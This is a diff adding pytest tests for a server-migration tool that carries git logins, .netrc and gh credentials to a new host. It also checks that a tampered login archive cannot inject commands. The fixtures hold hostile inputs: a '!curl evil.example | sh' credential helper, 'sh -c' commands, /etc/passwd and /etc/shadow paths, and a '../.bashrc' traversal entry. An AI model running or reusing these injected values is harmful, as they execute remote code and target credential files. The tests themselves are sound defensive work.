@@ -1,7 +1,8 @@
 """The agent's side of a server move: forwarding in the proxy, a database
-volume copied whole, Redis logins carried along."""
+volume copied whole, Redis logins carried along, the git login too."""
 
 import io
+import json
 import os
 import tarfile
 
@@ -158,3 +159,94 @@ def test_redis_users_are_read_from_the_config(tmp_path, monkeypatch):
     )
     assert moving._redis_users("cache") == b"user app on #abc ~* &* +@all\n"
     assert moving._redis_users("other") is None
+
+
+def _login_archive(members):
+    buf = io.BytesIO()
+    with tarfile.open(fileobj=buf, mode="w:gz") as tar:
+        for arc, data in members:
+            info = tarfile.TarInfo(arc)
+            info.size = len(data)
+            tar.addfile(info, io.BytesIO(data))
+    buf.seek(0)
+    return tarfile.open(fileobj=buf, mode="r:gz")
+
+
+def _settings(home):
+    out = moving._git("--list").stdout.decode()
+    assert str(home) in moving.GIT_HOME
+    return out.splitlines()
+
+
+def test_the_git_login_goes_along(tmp_path, monkeypatch):
+    old, new = tmp_path / "old", tmp_path / "new"
+    old.mkdir()
+    new.mkdir()
+    monkeypatch.setattr(moving, "GIT_HOME", str(old))
+    for key, value in [
+        ("credential.helper", "store"),
+        ("credential.https://github.com.username", "deploy"),
+        ("url.https://deploy:s3cret@github.com/.insteadOf", "https://github.com/"),
+        ("credential.helper", "!sh -c 'touch /tmp/owned'"),
+        ("user.email", "me@example.com"),
+    ]:
+        assert moving._git("--add", key, value).returncode == 0
+    (old / ".git-credentials").write_text("https://deploy:s3cret@github.com\n")
+    (old / ".config" / "gh").mkdir(parents=True)
+    (old / ".config" / "gh" / "hosts.yml").write_text("github.com:\n  user: me\n")
+    (old / ".netrc").write_text("machine github.com login deploy password s3cret\n")
+    events = []
+    packed = moving._git_login(lambda kind, text: events.append((kind, text)))
+    settings = json.loads(dict(packed)[moving.GIT_SETTINGS])
+    keys = [key for key, _ in settings]
+    assert ["credential.helper", "store"] in settings
+    assert "credential.https://github.com.username" in keys
+    # Never commands (they'd run as root there), nor what isn't a login.
+    assert not any(value.startswith("!") for _, value in settings)
+    assert not any(key.startswith("user.") for key in keys)
+    assert ("warn", "1 git login settings aren't copied (custom helpers)") in events
+    assert "s3cret" not in repr(events)
+
+    # The new server has a login of its own: it stays.
+    monkeypatch.setattr(moving, "GIT_HOME", str(new))
+    moving._git("--add", "credential.helper", "store")
+    (new / ".git-credentials").write_text("https://me:own@gitlab.com\n")
+    (new / ".netrc").write_text("machine gitlab.com login me password own\n")
+    added = moving._merge_git_login(_login_archive(packed), lambda *_: None)
+    assert added == {"settings": 2, "logins": 2}
+    lines = _settings(new)
+    assert lines.count("credential.helper=store") == 1
+    assert "credential.https://github.com.username=deploy" in lines
+    assert (new / ".git-credentials").read_text().splitlines() == [
+        "https://me:own@gitlab.com",
+        "https://deploy:s3cret@github.com",
+    ]
+    assert (new / ".git-credentials").stat().st_mode & 0o777 == 0o600
+    assert "gitlab.com" in (new / ".netrc").read_text()
+    assert (new / ".config" / "gh" / "hosts.yml").stat().st_mode & 0o777 == 0o600
+    # Copying again adds nothing.
+    again = moving._merge_git_login(_login_archive(packed), lambda *_: None)
+    assert again == {"settings": 0, "logins": 0}
+
+
+def test_a_git_login_archive_cant_slip_in_commands(tmp_path, monkeypatch):
+    monkeypatch.setattr(moving, "GIT_HOME", str(tmp_path))
+    settings = [
+        ["credential.helper", "!curl evil.example | sh"],
+        ["credential.helper", "store --file=/etc/passwd"],
+        ["core.sshCommand", "sh -c id"],
+        ["url.https://github.com/.insteadOf", "a\nb"],
+        ["credential.helper", "!/usr/bin/gh auth git-credential"],
+    ]
+    archive = _login_archive(
+        [
+            (moving.GIT_SETTINGS, json.dumps(settings).encode()),
+            ("git/credentials", b"not-a-url\nfile:///etc/shadow\n"),
+            ("../.bashrc", b"id\n"),
+        ]
+    )
+    added = moving._merge_git_login(archive, lambda *_: None)
+    assert added == {"settings": 1, "logins": 0}
+    assert _settings(tmp_path) == ["credential.helper=!/usr/bin/gh auth git-credential"]
+    assert not (tmp_path / ".git-credentials").exists()
+    assert not (tmp_path.parent / ".bashrc").exists()
